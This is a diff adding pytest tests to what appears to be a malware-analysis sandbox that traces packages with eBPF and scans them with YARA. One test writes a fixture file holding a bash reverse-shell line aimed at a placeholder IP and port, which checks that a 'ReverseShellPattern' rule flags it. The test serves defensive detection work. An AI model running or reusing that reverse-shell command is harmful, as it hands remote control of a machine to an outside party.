@@ -287,12 +287,14 @@ def test_run_sandbox_ebpf_orchestration_flow(tmp_path):
 
     execution_order = []
 
-    def mock_ebpf_init(self, cgroup_id, loader_path="tracetree-loader", timeout=None, check_platform=True):
+    def mock_ebpf_init(self, cgroup_id, loader_path="tracetree-loader", timeout=None, check_platform=True, framed=None):
         assert cgroup_id == 777777
         assert loader_path == "test-loader"
+        assert framed is True
         self.cgroup_id = cgroup_id
         self.loader_path = loader_path
         self.timeout = timeout
+        self.framed = framed
         self.proc = MagicMock()
 
     def mock_ebpf_start(self):
@@ -786,4 +788,206 @@ def test_container_early_exit_before_cgroup_resolution():
         assert error_data["stats"]["container_exit_code"] == 137
         assert any("Container exited before cgroup v2 directory" in e for e in error_data["stats"]["errors"])
         mock_container.remove.assert_called_with(force=True)
+
+
+# =========================================================================== #
+#  7. CLI check --loader-path, Failure Exit Codes & eBPF YARA/N-gram Pipeline
+# =========================================================================== #
+
+
+def test_cli_check_accepts_and_forwards_loader_path(runner, tmp_path):
+    """Verify check --engine=ebpf --loader-path forwards loader_path to prereqs and run_sandbox."""
+    sample = tmp_path / "sample.sh"
+    sample.write_text("#!/bin/sh\necho ok\n", encoding="utf-8")
+
+    with patch("cli.check_docker_preflight"), \
+         patch("sandbox.sandbox.check_ebpf_prerequisites") as mock_check, \
+         patch("cli.run_sandbox") as mock_run, \
+         patch("graph.builder.build_cascade_graph", return_value={"nodes": [], "edges": [], "stats": {}}), \
+         patch("ml.detector.detect_anomaly") as mock_detect:
+        from ml.detector import AnomalyVerdict
+        mock_detect.return_value = AnomalyVerdict(False, 5.0, None, [])
+        mock_run.return_value = (str(tmp_path / "sample_ebpf.json"), {"events": [{"type": "execve", "target": "/bin/echo"}], "processes": {}, "flags": []})
+        res = runner.invoke(
+            app,
+            ["check", str(sample), "--engine=ebpf", "--loader-path=/custom/loader"],
+        )
+
+    assert res.exit_code == 0
+    mock_check.assert_called_once_with(loader_path="/custom/loader")
+    _, kwargs = mock_run.call_args
+    assert kwargs["engine"] == "ebpf"
+    assert kwargs["loader_path"] == "/custom/loader"
+
+
+def test_cli_check_exits_nonzero_on_sandbox_failure(runner, tmp_path):
+    """Verify check exits non-zero when eBPF or strace sandbox fails or returns container_exit_code with empty events."""
+    sample = tmp_path / "sample.sh"
+    sample.write_text("#!/bin/sh\nexit 1\n", encoding="utf-8")
+
+    with patch("cli.check_docker_preflight"), \
+         patch("sandbox.sandbox.check_ebpf_prerequisites"), \
+         patch("cli.run_sandbox", return_value=("", {})):
+        res_empty = runner.invoke(app, ["check", str(sample), "--engine=ebpf"])
+    assert res_empty.exit_code != 0
+
+    err_payload = {
+        "events": [],
+        "flags": [],
+        "stats": {"events_decoded": 0, "container_exit_code": 137},
+    }
+    with patch("cli.check_docker_preflight"), \
+         patch("sandbox.sandbox.check_ebpf_prerequisites"), \
+         patch("cli.run_sandbox", return_value=(str(tmp_path / "err_ebpf.json"), err_payload)):
+        res_exit = runner.invoke(app, ["check", str(sample), "--engine=ebpf"])
+    assert res_exit.exit_code != 0
+
+    with patch("cli.check_docker_preflight"), \
+         patch("cli.run_sandbox", return_value=""):
+        res_strace = runner.invoke(app, ["check", str(sample), "--engine=strace"])
+    assert res_strace.exit_code != 0
+
+
+def test_cli_analyze_exits_nonzero_on_run_sandbox_failure(runner, tmp_path, monkeypatch):
+    """Verify analyze exits 1 on run_sandbox '' / EbpfLoaderError / container_exit_code with empty events."""
+    monkeypatch.chdir(tmp_path)
+
+    with patch("cli.check_docker_preflight"), \
+         patch("cli.determine_target_type", return_value="pip"), \
+         patch("sandbox.sandbox.run_sandbox", return_value=""):
+        res_strace_fail = runner.invoke(app, ["analyze", "broken-pkg"])
+    assert res_strace_fail.exit_code != 0
+    assert "CLEAN" not in res_strace_fail.stdout
+
+    err_log = tmp_path / "broken_pip_ebpf.json"
+    err_log.write_text("{}", encoding="utf-8")
+    err_payload = {
+        "events": [],
+        "flags": [],
+        "stats": {"events_decoded": 0, "container_exit_code": 137},
+    }
+    with patch("cli.check_docker_preflight"), \
+         patch("sandbox.sandbox.check_ebpf_prerequisites"), \
+         patch("cli.determine_target_type", return_value="pip"), \
+         patch("sandbox.sandbox.run_sandbox", return_value=(str(err_log), err_payload)):
+        res_ebpf_exit = runner.invoke(app, ["analyze", "broken-pkg", "--engine=ebpf"])
+    assert res_ebpf_exit.exit_code != 0
+    assert "CLEAN" not in res_ebpf_exit.stdout
+
+    with patch("cli.check_docker_preflight"), \
+         patch("sandbox.sandbox.check_ebpf_prerequisites"), \
+         patch("cli.determine_target_type", return_value="pip"), \
+         patch("sandbox.sandbox.run_sandbox", side_effect=EbpfLoaderError("loader crashed")):
+        res_loader_err = runner.invoke(app, ["analyze", "broken-pkg", "--engine=ebpf"])
+    assert res_loader_err.exit_code != 0
+    assert "CLEAN" not in res_loader_err.stdout
+
+
+def test_perform_analysis_ebpf_skips_json_yara_scans_qdir_and_uses_event_ngrams(tmp_path):
+    """
+    Verify perform_analysis(engine='ebpf'):
+    - Passes log_path=None and package_dir=<qdir> from *_ebpf.qdir to scan_with_yara
+    - Computes syscall n-grams via extract_ngrams_from_events instead of parsing *_ebpf.json as strace
+    """
+    from rich.console import Console
+    from rich.progress import Progress
+    from cli import perform_analysis
+
+    logs_dir = tmp_path / "logs"
+    logs_dir.mkdir()
+    ebpf_json = logs_dir / "demo_pip_ebpf.json"
+    ebpf_json.write_text('{"events": [{"type": "execve"}]}', encoding="utf-8")
+
+    qdir = tmp_path / ".tracetree" / "quarantine" / "demo_pip_ebpf"
+    qdir.mkdir(parents=True)
+    (qdir / "payload.py").write_text('os.system("/bin/bash -i >& /dev/tcp/198.51.100.88/4444")\n', encoding="utf-8")
+    ebpf_json.with_suffix(".qdir").write_text(str(qdir), encoding="utf-8")
+
+    parsed_ebpf = {
+        "processes": {
+            "101": {
+                "pid": "101",
+                "command": "python3",
+                "type": "process",
+                "children": [],
+                "network": ["93.184.216.34:443"],
+                "files": ["/etc/hosts"],
+                "syscall_counts": {"execve": 1, "openat": 1, "connect": 1},
+            }
+        },
+        "parent_map": {},
+        "events": [
+            {"pid": "101", "type": "execve", "target": "/usr/bin/python3", "severity": 0.0, "phase": "post_exec", "relative_ms": 0.0, "sequence_id": 1},
+            {"pid": "101", "type": "openat", "target": "/etc/hosts", "severity": 0.0, "phase": "post_exec", "relative_ms": 1.0, "sequence_id": 2, "details": {}},
+            {"pid": "101", "type": "connect", "target": "93.184.216.34:443", "severity": 0.0, "phase": "post_exec", "relative_ms": 2.0, "sequence_id": 3, "details": {"category": "public", "risk_score": 0.0}},
+        ],
+        "flags": [],
+        "network_destinations": ["93.184.216.34:443"],
+        "total_severity_score": 0.0,
+        "has_timestamps": True,
+        "event_count": 3,
+    }
+
+    yara_calls = []
+    import monitor.yara as _yara_mod
+    _real_yara = _yara_mod.scan_with_yara
+
+    def _spy_yara(log_path=None, package_dir=None):
+        yara_calls.append((log_path, package_dir))
+        return _real_yara(log_path=log_path, package_dir=package_dir)
+
+    con = Console(quiet=True)
+    with patch("sandbox.sandbox.run_sandbox", return_value=(str(ebpf_json), parsed_ebpf)), \
+         patch("monitor.yara.scan_with_yara", side_effect=_spy_yara), \
+         patch("ml.detector.detect_anomaly", return_value=(False, 10.0)):
+        with Progress(console=con, disable=True) as prog:
+            is_mal, conf, graph_data, pdata, sigs, temps, yara_m, ng_data, lpath = perform_analysis(
+                "demo", "pip", prog, con, workspace_root=str(tmp_path), engine="ebpf"
+            )
+
+    assert yara_calls == [(None, str(qdir))]
+    assert any(m["rule_name"] == "ReverseShellPattern" for m in yara_m)
+    assert is_mal is True  # critical/high YARA fuses to malicious
+    assert ng_data["total_syscalls"] == 3
+    assert ng_data["categories"] == ["proc_exec", "file_open", "net_connect"]
+    assert ng_data["top_ngrams"] == [("proc_exec,file_open,net_connect", 1)]
+
+
+def test_run_sandbox_ebpf_writes_matching_ebpf_qdir_sidecar(tmp_path, monkeypatch):
+    """Verify run_sandbox(engine='ebpf') writes *_ebpf.qdir matching *_ebpf.json."""
+    import tarfile
+
+    monkeypatch.chdir(tmp_path)
+
+    pkg_tar_stream = io.BytesIO()
+    with tarfile.open(fileobj=pkg_tar_stream, mode="w") as tar:
+        content = b"print('evil')\n"
+        ti = tarfile.TarInfo(name="pkg_extracted/evil.py")
+        ti.size = len(content)
+        tar.addfile(ti, io.BytesIO(content))
+    pkg_tar = pkg_tar_stream.getvalue()
+
+    mock_docker_client = MagicMock()
+    mock_container = MagicMock()
+    mock_container.id = "c_qdir_ebpf"
+    mock_container.status = "exited"
+    mock_container.attrs = {"Id": "c_qdir_ebpf", "State": {"ExitCode": 0, "Pid": 1234}}
+    mock_container.get_archive.return_value = ([pkg_tar], {})
+    mock_docker_client.containers.run.return_value = mock_container
+
+    with patch("docker.from_env", return_value=mock_docker_client), \
+         patch("sandbox.sandbox.check_ebpf_prerequisites"), \
+         patch("sandbox.sandbox.find_container_cgroup_id", return_value=777), \
+         patch("sandbox.sandbox.EbpfEngine.start"), \
+         patch("sandbox.sandbox.EbpfEngine.read_stream"), \
+         patch("sandbox.sandbox.EbpfEngine.stop", return_value=0), \
+         patch("sandbox.sandbox.EbpfEngine.get_parsed_data", return_value={"events": [{"type": "execve"}], "flags": [], "stats": {"events_decoded": 1}}):
+        log_path, _ = run_sandbox("evil-pkg", target_type="pip", engine="ebpf")
+
+    assert log_path.endswith("evil-pkg_pip_ebpf.json")
+    sidecar = Path(log_path).with_suffix(".qdir")
+    assert sidecar.exists()
+    qdir_path = Path(sidecar.read_text(encoding="utf-8").strip())
+    assert qdir_path.name == "evil-pkg_pip_ebpf"
+    assert (qdir_path / "pkg_extracted" / "evil.py").is_file()
 
